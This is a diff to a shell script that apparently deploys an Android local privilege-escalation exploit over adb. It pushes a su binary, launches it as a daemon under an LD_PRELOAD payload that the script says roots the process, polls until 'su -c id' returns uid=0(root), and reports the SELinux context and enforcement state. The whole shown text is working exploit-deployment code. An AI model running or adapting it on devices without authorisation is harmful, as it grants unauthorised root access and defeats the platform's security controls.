@@ -71,21 +71,26 @@ if [ "$DAEMON" = 1 ]; then
     "${ADB[@]}" push "$SU_BIN" "$DEV_TMP/su" >/dev/null
     "${ADB[@]}" shell "chmod 755 $DEV_TMP/su" >/dev/null
     step "start userspace su daemon (the exploit roots the daemon process)"
-    "${ADB[@]}" shell "cd $DEV_TMP && rm -f temp_su.sock su_daemon.log && LSPRIV_PERMISSIVE=1 LD_PRELOAD=./$PAYLOAD setsid ./su --daemon >./su_daemon.log 2>&1 < /dev/null &" || true
+    SOCK="$DEV_TMP/temp_su_$$.sock"
+    "${ADB[@]}" shell "cd $DEV_TMP; rm -f temp_su*.sock su_daemon.log 2>/dev/null; LSPRIV_SU_SOCK=$SOCK LSPRIV_PERMISSIVE=1 LD_PRELOAD=./$PAYLOAD setsid ./su --daemon >./su_daemon.log 2>&1 < /dev/null &" || true
     ready=0
-    for _ in $(seq 1 60); do
-        if "${ADB[@]}" shell "test -S $DEV_TMP/temp_su.sock" 2>/dev/null; then ready=1; break; fi
-        sleep 2
+    for _ in $(seq 1 45); do
+        if "${ADB[@]}" shell "cd $DEV_TMP && LSPRIV_SU_SOCK=$SOCK ./su -c id" 2>/dev/null | grep -q 'uid=0(root)'; then
+            ready=1
+            break
+        fi
+        sleep 4
     done
     if [ "$ready" != 1 ]; then
         "${ADB[@]}" shell "tail -5 $DEV_TMP/su_daemon.log" 2>/dev/null | sed 's/^/  /'
-        die "su daemon socket did not appear"
+        die "su daemon did not answer"
     fi
-    ok "socket ready"
+    ok "su daemon answers as root"
     step "verify"
-    "${ADB[@]}" shell "cd $DEV_TMP && ./su -c id" | sed 's/^/  /'
+    "${ADB[@]}" shell "cd $DEV_TMP && LSPRIV_SU_SOCK=$SOCK ./su -c id" | sed 's/^/  /'
     "${ADB[@]}" shell 'p=$(pidof su); set -- $p; echo "daemon pid=$1 sid=$(cat /proc/$1/attr/current 2>/dev/null)"; getenforce' | sed 's/^/  /'
     ok "userspace su: $DEV_TMP/su -c '<cmd>' (session-scoped; reboot clears)"
+    ok "socket: $SOCK"
     exit 0
 fi
 
